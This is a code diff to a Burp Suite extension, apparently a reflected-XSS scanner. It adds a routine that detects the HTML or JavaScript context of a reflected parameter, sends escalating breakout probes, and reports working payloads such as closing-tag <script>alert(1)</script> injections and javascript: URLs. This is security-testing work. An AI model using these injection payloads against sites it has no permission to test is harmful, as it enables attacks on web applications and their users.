@@ -36,6 +36,8 @@ import java.util.List;
 import java.util.Locale;
 import java.util.Properties;
 import java.util.Set;
+import java.util.Timer;
+import java.util.TimerTask;
 import java.util.TreeSet;
 import java.util.concurrent.ArrayBlockingQueue;
 import java.util.concurrent.ConcurrentHashMap;
@@ -141,7 +143,7 @@ public class BurpExtender extends AbstractTableModel
     private JLabel lblStat;
 
     private JCheckBox chkEnabled, chkProxy, chkRepeater, chkOther, chkCookie, chkStatic,
-            chkBinary, chkEncode, chkAppend, chkMissingCT, chkCustom, chkKeepProbe;
+            chkBinary, chkEncode, chkAppend, chkMissingCT, chkCustom, chkKeepProbe, chkXrayConfirm;
     private JTextField txtWhitelist, txtExcludeHosts, txtAllowPorts, txtDenyPorts,
             txtMethods, txtReqTypes, txtSkipParams, txtRandomLen, txtMaxParams,
             txtMaxRespKB, txtThreads, txtDelay, txtExcludePaths, txtSkipExts;
@@ -153,6 +155,10 @@ public class BurpExtender extends AbstractTableModel
 
     /** 防止「把配置回填到 UI」的过程里反复触发 syncConfig */
     private volatile boolean uiLoading = false;
+
+    /** 每次按键都全量同步太频繁：防抖 150ms 后才落盘配置 */
+    private final Timer syncTimer = new Timer("xiaxss-sync", true);
+    private TimerTask syncTask;
 
     // ------------------------------------------------------------------
     // 状态
@@ -401,6 +407,7 @@ public class BurpExtender extends AbstractTableModel
         chkEncode = formCheck(checks, "按参数类型自动编码 payload", c.encodePayload);
         chkAppend = formCheck(checks, "追加模式（保留原值）", c.appendMode);
         chkMissingCT = formCheck(checks, "允许响应缺少 Content-Type", c.allowMissingCT);
+        chkXrayConfirm = formCheck(checks, "xray 式上下文确认（自动验证可执行）", c.xrayConfirm);
 
         JPanel p = group("监控与处理");
         GridBagConstraints gc = new GridBagConstraints();
@@ -456,8 +463,12 @@ public class BurpExtender extends AbstractTableModel
                 stdout.println("已恢复默认 XSS 可解析类型：" + DEFAULT_TYPES);
             }
         });
+        JScrollPane typesScroll = new JScrollPane(txtTypes);
+        typesScroll.setHorizontalScrollBarPolicy(JScrollPane.HORIZONTAL_SCROLLBAR_NEVER);
+        typesScroll.setVerticalScrollBarPolicy(JScrollPane.VERTICAL_SCROLLBAR_AS_NEEDED);
+        typesScroll.getVerticalScrollBar().setUnitIncrement(16);
         JPanel typesWrap = new JPanel(new BorderLayout(0, 2));
-        typesWrap.add(new JScrollPane(txtTypes), BorderLayout.CENTER);
+        typesWrap.add(typesScroll, BorderLayout.CENTER);
         typesWrap.add(btnResetTypes, BorderLayout.SOUTH);
 
         GridBagConstraints lc = new GridBagConstraints();
@@ -610,14 +621,30 @@ public class BurpExtender extends AbstractTableModel
         top.add(chkKeepProbe);
         top.add(btnSavePayload);
 
-        txtPayload = new JTextArea(c.payloadText, 16, 30);
-        txtPayload.setLineWrap(false);
+        txtPayload = new JTextArea(c.payloadText, 16, 30) {
+            @Override
+            public Dimension getPreferredSize() {
+                return new Dimension(400, 260);
+            }
+
+            @Override
+            public boolean getScrollableTracksViewportWidth() {
+                return true;
+            }
+        };
+        txtPayload.setLineWrap(true);
+        txtPayload.setWrapStyleWord(false);
         txtPayload.setEditable(c.customEnabled);
         txtPayload.getDocument().addDocumentListener(new SyncDocListener());
 
+        JScrollPane payloadScroll = new JScrollPane(txtPayload);
+        payloadScroll.setHorizontalScrollBarPolicy(JScrollPane.HORIZONTAL_SCROLLBAR_NEVER);
+        payloadScroll.setVerticalScrollBarPolicy(JScrollPane.VERTICAL_SCROLLBAR_AS_NEEDED);
+        payloadScroll.getVerticalScrollBar().setUnitIncrement(16);
+
         JLabel hint = new JLabel("占位符：%s 或 {RAND} = 本次随机字符串；{V} = 参数原值；# 开头为注释");
         p.add(top, BorderLayout.NORTH);
-        p.add(new JScrollPane(txtPayload), BorderLayout.CENTER);
+        p.add(payloadScroll, BorderLayout.CENTER);
         p.add(hint, BorderLayout.SOUTH);
         return p;
     }
@@ -635,17 +662,17 @@ public class BurpExtender extends AbstractTableModel
     private class SyncDocListener implements DocumentListener {
         @Override
         public void insertUpdate(DocumentEvent e) {
-            syncConfig();
+            scheduleSync();
         }
 
         @Override
         public void removeUpdate(DocumentEvent e) {
-            syncConfig();
+            scheduleSync();
         }
 
         @Override
         public void changedUpdate(DocumentEvent e) {
-            syncConfig();
+            scheduleSync();
         }
     }
 
@@ -691,6 +718,7 @@ public class BurpExtender extends AbstractTableModel
                 c.whitelistOn = bool(props, "whitelist.on", c.whitelistOn);
                 c.customEnabled = bool(props, "custom.enabled", c.customEnabled);
                 c.keepProbe = bool(props, "custom.keep.probe", c.keepProbe);
+                c.xrayConfirm = bool(props, "xray.confirm", c.xrayConfirm);
                 c.whitelist = str(props, "whitelist", c.whitelist);
                 c.excludeHosts = str(props, "exclude.hosts", c.excludeHosts);
                 c.allowPorts = str(props, "allow.ports", c.allowPorts);
@@ -731,6 +759,7 @@ public class BurpExtender extends AbstractTableModel
         props.setProperty("whitelist.on", String.valueOf(c.whitelistOn));
         props.setProperty("custom.enabled", String.valueOf(c.customEnabled));
         props.setProperty("custom.keep.probe", String.valueOf(c.keepProbe));
+        props.setProperty("xray.confirm", String.valueOf(c.xrayConfirm));
         props.setProperty("whitelist", c.whitelist);
         props.setProperty("exclude.hosts", c.excludeHosts);
         props.setProperty("allow.ports", c.allowPorts);
@@ -803,6 +832,7 @@ public class BurpExtender extends AbstractTableModel
         to.whitelistOn = from.whitelistOn;
         to.customEnabled = from.customEnabled;
         to.keepProbe = from.keepProbe;
+        to.xrayConfirm = from.xrayConfirm;
         to.whitelist = from.whitelist;
         to.excludeHosts = from.excludeHosts;
         to.allowPorts = from.allowPorts;
@@ -861,6 +891,24 @@ public class BurpExtender extends AbstractTableModel
     }
 
     /** UI -> 配置（copy-on-write，工作线程只读快照） */
+    private void scheduleSync() {
+        if (syncTask != null) {
+            syncTask.cancel();
+        }
+        syncTask = new TimerTask() {
+            @Override
+            public void run() {
+                SwingUtilities.invokeLater(new Runnable() {
+                    @Override
+                    public void run() {
+                        syncConfig();
+                    }
+                });
+            }
+        };
+        syncTimer.schedule(syncTask, 150);
+    }
+
     private void syncConfig() {
         if (uiLoading || chkEnabled == null || txtPayload == null) {
             return;
@@ -879,6 +927,7 @@ public class BurpExtender extends AbstractTableModel
         c.whitelistOn = btnWhitelist.getText().equals("关闭白名单");
         c.customEnabled = chkCustom.isSelected();
         c.keepProbe = chkKeepProbe.isSelected();
+        c.xrayConfirm = chkXrayConfirm.isSelected();
         c.whitelist = txtWhitelist.getText();
         c.excludeHosts = txtExcludeHosts.getText();
         c.allowPorts = txtAllowPorts.getText();
@@ -937,6 +986,7 @@ public class BurpExtender extends AbstractTableModel
             txtDelay.setText(String.valueOf(c.delayMs));
             chkCustom.setSelected(c.customEnabled);
             chkKeepProbe.setSelected(c.keepProbe);
+            chkXrayConfirm.setSelected(c.xrayConfirm);
             txtPayload.setText(c.payloadText);
             txtPayload.setEditable(c.customEnabled);
         } finally {
@@ -1288,6 +1338,24 @@ public class BurpExtender extends AbstractTableModel
                             }
                         } catch (Throwable ignore) {
                             // 原始对象不可标注（如右键选择的临时项）时忽略
+                        }
+                        // xray 式分级确认：仅对内置随机探针、反射在响应体时执行。
+                        // 逐级验证上下文闭合与标签原样回显，通过则升级为"已确认可执行"
+                        if (c.xrayConfirm && inBody >= 0 && pl.text.equals(pl.token)) {
+                            String exploit = xrayConfirm(req, p, service, c, paramName, type,
+                                    entry, group, attackResp, inBody, pl.token);
+                            if (exploit != null) {
+                                context = "已确认可执行 → " + exploit;
+                                try {
+                                    if (original != null) {
+                                        original.setHighlight("orange");
+                                        original.setComment("xia XSS 已确认 " + paramName
+                                                + " | " + exploit);
+                                    }
+                                } catch (Throwable ignore) {
+                                    // 原始对象不可标注时忽略
+                                }
+                            }
                         }
                     }
                 } else if (error == null) {
@@ -1828,6 +1896,398 @@ public class BurpExtender extends AbstractTableModel
         return n;
     }
 
+    // ======================================================================
+    // xray 式上下文分级确认
+    // 思路（对 xray xss 模块的黑盒行为还原）：
+    //   1) 随机 marker 反射命中后，先做结构化上下文识别（首个回显点）；
+    //   2) 按上下文逐级发送"确认 probe"，每一级都必须原样（区分大小写）回显才进入下一级；
+    //   3) 末级使用随机大小写的 <script> 标签包裹 marker，浏览器大小写不敏感而
+    //      服务端一旦改写/转义/过滤就会失配，因此末级原样回显 = 高置信可执行；
+    //   4) 命中后输出与末级同构、marker 替换为 alert(1)/prompt(1) 的最终 payload。
+    // ======================================================================
+
+    /** 结构化上下文种类 */
+    private static final int XK_BODY = 0;          // HTML 文本
+    private static final int XK_COMMENT = 1;       // HTML 注释内
+    private static final int XK_TITLE = 2;         // <title> 内
+    private static final int XK_TEXTAREA = 3;      // <textarea> 内
+    private static final int XK_SCRIPT_DQ = 4;     // <script> 内双引号字符串
+    private static final int XK_SCRIPT_SQ = 5;     // <script> 内单引号字符串
+    private static final int XK_SCRIPT_BARE = 6;   // <script> 内裸 JS
+    private static final int XK_ATTR_DQ = 7;       // 双引号属性值
+    private static final int XK_ATTR_SQ = 8;       // 单引号属性值
+    private static final int XK_ATTR_UNQUOTED = 9; // 无引号属性值
+    private static final int XK_ATTR_URL = 10;     // URL 型属性（href/src/...）
+    private static final int XK_HEADER = 11;       // 仅响应头（无法做上下文确认）
+
+    /** URL 型属性：值被当链接解析，可直接 javascript: 方案注入 */
+    private static final String[] URL_ATTRS = {
+            "href", "src", "action", "formaction", "data", "poster", "background",
+            "codebase", "cite", "longdesc", "usemap", "profile", "manifest", "srcdoc"};
+
+    private static class XContext {
+        final int kind;
+        final String attrName;
+
+        XContext(int kind, String attrName) {
+            this.kind = kind;
+            this.attrName = attrName;
+        }
+    }
+
+    /**
+     * 结构化上下文识别：在首个回显点附近向前回扫（与 analyzeContext 同窗口），
+     * 依次判定 注释 / title / textarea / script(含引号状态) / 标签属性(含引号状态与属性名) / 正文。
+     */
+    private static XContext detectXContext(byte[] resp, int hitIndex, String token) {
+        int start = Math.max(0, hitIndex - 2048);
+        int end = Math.min(resp.length, hitIndex + token.length() + 256);
+        if (start >= end) {
+            return new XContext(XK_BODY, null);
+        }
+        String body = new String(resp, start, end - start, StandardCharsets.ISO_8859_1);
+        int idx = body.indexOf(token);
+        if (idx < 0) {
+            return new XContext(XK_BODY, null);
+        }
+        String before = body.substring(0, idx).toLowerCase(Locale.ROOT);
+
+        if (before.lastIndexOf("<!--") > before.lastIndexOf("-->")) {
+            return new XContext(XK_COMMENT, null);
+        }
+        if (before.lastIndexOf("<title") > before.lastIndexOf("</title")) {
+            return new XContext(XK_TITLE, null);
+        }
+        if (before.lastIndexOf("<textarea") > before.lastIndexOf("</textarea")) {
+            return new XContext(XK_TEXTAREA, null);
+        }
+        int scriptOpen = before.lastIndexOf("<script");
+        int scriptClose = before.lastIndexOf("</script");
+        if (scriptOpen > scriptClose) {
+            // script 内部：按开标签 > 到回显点之间的引号奇偶判断字符串状态
+            int gt = before.indexOf('>', scriptOpen);
+            String seg = gt >= 0 ? before.substring(gt + 1) : "";
+            boolean dq = countChar(seg, '"') % 2 == 1;
+            boolean sq = countChar(seg, '\'') % 2 == 1;
+            if (dq) {
+                return new XContext(XK_SCRIPT_DQ, null);
+            }
+            if (sq) {
+                return new XContext(XK_SCRIPT_SQ, null);
+            }
+            return new XContext(XK_SCRIPT_BARE, null);
+        }
+        int lt = before.lastIndexOf('<');
+        int gt = before.lastIndexOf('>');
+        if (lt > gt) {
+            // 标签内：按引号奇偶判断属性值状态，并尝试取当前属性名
+            String tag = before.substring(lt);
+            boolean dq = countChar(tag, '"') % 2 == 1;
+            boolean sq = countChar(tag, '\'') % 2 == 1;
+            String attr = attrNameBefore(tag, dq ? '"' : '\'');
+            if (dq || sq) {
+                // 事件处理器属性（on*）里是 JS：进一步判断内部 JS 字符串的引号状态，
+                // xray 对 onclick="go('X')" 这类位置会用 '-x-' 单引号 breakout
+                if (attr != null && attr.startsWith("on")) {
+                    String inner = tag.substring(Math.min(tag.lastIndexOf(dq ? '"' : '\'') + 1,
+                            tag.length()));
+                    boolean idq = countChar(inner, '"') % 2 == 1;
+                    boolean isq = countChar(inner, '\'') % 2 == 1;
+                    if (idq) {
+                        return new XContext(XK_SCRIPT_DQ, attr);
+                    }
+                    if (isq) {
+                        return new XContext(XK_SCRIPT_SQ, attr);
+                    }
+                    return new XContext(XK_SCRIPT_BARE, attr);
+                }
+                if (dq) {
+                    return new XContext(isUrlAttr(attr) ? XK_ATTR_URL : XK_ATTR_DQ, attr);
+                }
+                return new XContext(isUrlAttr(attr) ? XK_ATTR_URL : XK_ATTR_SQ, attr);
+            }
+            return new XContext(XK_ATTR_UNQUOTED, attr);
+        }
+        return new XContext(XK_BODY, null);
+    }
+
+    /** 在标签片段里找紧邻最后一个未闭合引号之前的属性名，如 <img src="abc → src */
+    private static String attrNameBefore(String tag, char quote) {
+        int q = tag.lastIndexOf(quote);
+        if (q <= 0) {
+            return null;
+        }
+        int eq = -1;
+        for (int i = q - 1; i >= 0; i--) {
+            char ch = tag.charAt(i);
+            if (ch == '=') {
+                eq = i;
+                break;
+            }
+            if (ch == '<' || ch == '>') {
+                return null;
+            }
+        }
+        if (eq <= 0) {
+            return null;
+        }
+        int s = eq;
+        while (s > 0 && (Character.isLetterOrDigit(tag.charAt(s - 1))
+                || tag.charAt(s - 1) == '-' || tag.charAt(s - 1) == '_' || tag.charAt(s - 1) == ':')) {
+            s--;
+        }
+        String name = tag.substring(s, eq).trim().toLowerCase(Locale.ROOT);
+        return name.length() == 0 ? null : name;
+    }
+
+    private static boolean isUrlAttr(String name) {
+        if (name == null) {
+            return false;
+        }
+        for (String a : URL_ATTRS) {
+            if (a.equals(name)) {
+                return true;
+            }
+        }
+        return false;
+    }
+
+    /** 纯小写字母随机串（xray 观测：marker 20 位、伪标签 10 位、探测词 8 位，均为 a-z） */
+    private String randomLetters(int len) {
+        final String chars = "abcdefghijklmnopqrstuvwxyz";
+        StringBuilder sb = new StringBuilder(len);
+        for (int i = 0; i < len; i++) {
+            sb.append(chars.charAt(random.nextInt(chars.length())));
+        }
+        return sb.toString();
+    }
+
+    /** 每个字母独立随机大小写：<script> 的变体如 sCrIpT / ScRiPt，验证服务端是否原样保留 */
+    private String mixedTag(String tag) {
+        StringBuilder sb = new StringBuilder(tag.length());
+        for (int i = 0; i < tag.length(); i++) {
+            char ch = tag.charAt(i);
+            if (random.nextBoolean()) {
+                sb.append(Character.toUpperCase(ch));
+            } else {
+                sb.append(ch);
+            }
+        }
+        return sb.toString();
+    }
+
+    /** 确认链的一步：probe 文本 + 该步用到的随机 token（用于反射定位与误报排除） */
+    private static class XStep {
+        final String probe;
+        final String token;
+        final boolean final_;
+
+        XStep(String probe, String token, boolean fin) {
+            this.probe = probe;
+            this.token = token;
+            this.final_ = fin;
+        }
+    }
+
+    /**
+     * 按上下文构造确认链。tagOpen/tagClose 用随机大小写，两处独立随机。
+     * JS/URL 上下文用 prompt(1)，标签类上下文用 alert(1)。
+     */
+    private List<XStep> buildXChain(int kind, String t10, String w8) {
+        List<XStep> steps = new ArrayList<XStep>();
+        String open = "<" + mixedTag("script") + ">" + t10 + "</" + mixedTag("script") + ">";
+        switch (kind) {
+            case XK_COMMENT:
+                steps.add(new XStep("--><" + t10 + ">", t10, false));
+                steps.add(new XStep("-->" + open, t10, true));
+                break;
+            case XK_TITLE:
+                steps.add(new XStep("</" + mixedTag("title") + "><" + t10 + ">", t10, false));
+                steps.add(new XStep("</" + mixedTag("title") + ">" + open, t10, true));
+                break;
+            case XK_TEXTAREA:
+                steps.add(new XStep("</" + mixedTag("textarea") + "><" + t10 + ">", t10, false));
+                steps.add(new XStep("</" + mixedTag("textarea") + ">" + open, t10, true));
+                break;
+            case XK_ATTR_DQ:
+                steps.add(new XStep("\"" + w8 + "=\"", w8, false));
+                steps.add(new XStep("\">" + w8, w8, false));
+                steps.add(new XStep("\"><" + t10 + ">", t10, false));
+                steps.add(new XStep("\">" + open, t10, true));
+                break;
+            case XK_ATTR_SQ:
+                steps.add(new XStep("'" + w8 + "='", w8, false));
+                steps.add(new XStep("'>" + w8, w8, false));
+                steps.add(new XStep("'><" + t10 + ">", t10, false));
+                steps.add(new XStep("'>" + open, t10, true));
+                break;
+            case XK_ATTR_UNQUOTED:
+                // 无引号属性里注入的 > 会提前闭合原标签，后续内容等价于正文
+                steps.add(new XStep("<" + t10 + ">", t10, false));
+                steps.add(new XStep(open, t10, true));
+                break;
+            case XK_ATTR_URL:
+                steps.add(new XStep("javascript:" + w8, w8, true));
+                break;
+            case XK_SCRIPT_DQ:
+            case XK_SCRIPT_BARE:
+                steps.add(new XStep(w8, w8, false));
+                steps.add(new XStep("\"-" + w8 + "-\"", w8, true));
+                break;
+            case XK_SCRIPT_SQ:
+                steps.add(new XStep(w8, w8, false));
+                steps.add(new XStep("'-" + w8 + "-'", w8, true));
+                break;
+            case XK_BODY:
+            default:
+                steps.add(new XStep("<" + t10 + ">", t10, false));
+                steps.add(new XStep(open, t10, true));
+                break;
+        }
+        return steps;
+    }
+
+    /** 上下文名（确认链日志用） */
+    private static String xKindName(int kind) {
+        switch (kind) {
+            case XK_COMMENT:
+                return "HTML 注释内";
+            case XK_TITLE:
+                return "<title> 内";
+            case XK_TEXTAREA:
+                return "<textarea> 内";
+            case XK_SCRIPT_DQ:
+                return "script 内双引号字符串";
+            case XK_SCRIPT_SQ:
+                return "script 内单引号字符串";
+            case XK_SCRIPT_BARE:
+                return "script 内裸 JS";
+            case XK_ATTR_DQ:
+                return "双引号属性值";
+            case XK_ATTR_SQ:
+                return "单引号属性值";
+            case XK_ATTR_UNQUOTED:
+                return "无引号属性值";
+            case XK_ATTR_URL:
+                return "URL 型属性值";
+            case XK_HEADER:
+                return "响应头";
+            default:
+                return "HTML 文本 / 正文";
+        }
+    }
+
+    /** 末级 probe -> 最终 exploit：同构模板，随机 token 替换为 alert(1) / prompt(1) */
+    private static String xFinalPayload(XStep step) {
+        if (step.probe.startsWith("javascript:")) {
+            return "javascript:prompt(1)//";
+        }
+        if (step.probe.contains("-" + step.token + "-")) {
+            return step.probe.replace("-" + step.token + "-", "-prompt(1)-");
+        }
+        return step.probe.replace(step.token, "alert(1)");
+    }
+
+    /**
+     * 对一个已确认存在反射的参数执行 xray 式分级确认。
+     * 返回最终 exploit payload；任一级未原样回显即中断，返回 null（保留原反射命中结论）。
+     * 每一级请求都会写入探测明细，末级命中打橙色高亮 + payload 备注。
+     */
+    private String xrayConfirm(byte[] req, IParameter p, IHttpService service, Config c,
+                               String paramName, byte pType, LogEntry entry, String group,
+                               byte[] attackResp, int hitIdx, String marker) {
+        XContext ctx = detectXContext(attackResp, hitIdx, marker);
+        if (ctx.kind == XK_HEADER) {
+            return null;
+        }
+        String t10 = randomLetters(10);
+        String w8 = randomLetters(8);
+        List<XStep> steps = buildXChain(ctx.kind, t10, w8);
+        String kindLabel = xKindName(ctx.kind) + "（xray 确认）";
+        stdout.println("xray 确认：" + paramName + " @ " + kindLabel + "，共 " + steps.size() + " 级");
+
+        for (int i = 0; i < steps.size(); i++) {
+            if (!cfg.enabled) {
+                return null;
+            }
+            XStep step = steps.get(i);
+            byte[] newReq = replaceParameterValue(req, p, step.probe, c.encodePayload);
+            if (newReq == null) {
+                return null;
+            }
+            long t1 = System.currentTimeMillis();
+            IHttpRequestResponse attack = null;
+            String error = null;
+            try {
+                attack = callbacks.makeHttpRequest(service, newReq);
+            } catch (Exception ex) {
+                error = String.valueOf(ex);
+            }
+            long cost = System.currentTimeMillis() - t1;
+
+            int status = 0;
+            boolean ok = false;
+            boolean exploit = false;
+            if (attack != null && attack.getResponse() != null) {
+                byte[] resp = attack.getResponse();
+                IResponseInfo ri = helpers.analyzeResponse(resp);
+                status = ri.getStatusCode();
+                int off = ri.getBodyOffset();
+                if (off < 0 || off > resp.length) {
+                    off = 0;
+                }
+                byte[] tokenBytes = step.token.getBytes(StandardCharsets.US_ASCII);
+                boolean inOriginal = indexOf(req, tokenBytes, 0, req.length) >= 0;
+                // 与 xray 一致：整条 probe 原样（区分大小写）出现在响应体才算通过
+                byte[] probeBytes = step.probe.getBytes(StandardCharsets.UTF_8);
+                int at = indexOf(resp, probeBytes, off, resp.length);
+                ok = !inOriginal && at >= 0;
+                if (ok && step.final_) {
+                    exploit = true;
+                    String payload = xFinalPayload(step);
+                    stdout.println("✔ xray 确认通过：" + paramName + " | " + kindLabel
+                            + " | payload=" + payload);
+                    try {
+                        if (entry != null && entry.rr != null) {
+                            entry.rr.setHighlight("orange");
+                            entry.rr.setComment("xia XSS 已确认 " + paramName + " | " + payload);
+                        }
+                    } catch (Throwable ignore) {
+                        // 原始对象不可标注时忽略
+                    }
+                    probes.add(new ProbeEntry(seq.getAndIncrement(), group, paramName,
+                            locationName(pType), payload, step.token, true,
+                            "已确认可执行（" + kindLabel + "）", status, cost, null,
+                            new Snapshot(attack)));
+                    return payload;
+                }
+            } else if (error == null) {
+                error = "无响应";
+            }
+            probes.add(new ProbeEntry(seq.getAndIncrement(), group, paramName,
+                    locationName(pType), step.probe, step.token, false,
+                    ok ? "xray 第 " + (i + 1) + "/" + steps.size() + " 级通过，继续"
+                       : "xray 第 " + (i + 1) + "/" + steps.size() + " 级中断（"
+                         + kindLabel + "）",
+                    status, cost, error, attack == null ? null : new Snapshot(attack)));
+            refreshTables();
+            if (!ok) {
+                stdout.println("xray 确认中断：" + paramName + " 第 " + (i + 1) + " 级未原样回显，"
+                        + "保留反射命中结论");
+                return null;
+            }
+            if (c.delayMs > 0) {
+                try {
+                    Thread.sleep(c.delayMs);
+                } catch (InterruptedException e1) {
+                    Thread.currentThread().interrupt();
+                    return null;
+                }
+            }
+        }
+        return null;
+    }
+
     public static String MD5(String key) {
         final char[] hex = "0123456789ABCDEF".toCharArray();
         try {
@@ -2295,6 +2755,8 @@ public class BurpExtender extends AbstractTableModel
         boolean whitelistOn = false;
         boolean customEnabled = false;
         boolean keepProbe = true;
+        /** xray 式上下文分级确认：marker 反射后按上下文逐级验证可执行性 */
+        boolean xrayConfirm = true;
         String whitelist = "";
         /** 默认排除教育、政府等敏感单位域名，避免误测 */
         String excludeHosts = "edu.cn,gov.cn";
